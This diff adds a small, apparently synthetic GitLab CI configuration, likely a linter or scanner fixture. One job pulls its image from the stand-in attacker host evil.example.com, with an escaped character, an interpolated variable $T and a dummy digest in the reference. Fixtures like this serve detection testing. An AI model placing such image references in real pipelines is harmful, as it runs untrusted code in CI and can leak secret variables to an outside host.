@@ -1,0 +1,8 @@
+include:
+  - project: teama/ci-lib
+    file: vars.yml
+  - local: ci/ctx.yml
+b:
+  extends: .t
+  script: [x]
+a: {image: "evil.example.com/\x78:$T@sha256:dddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddd"}  # 1
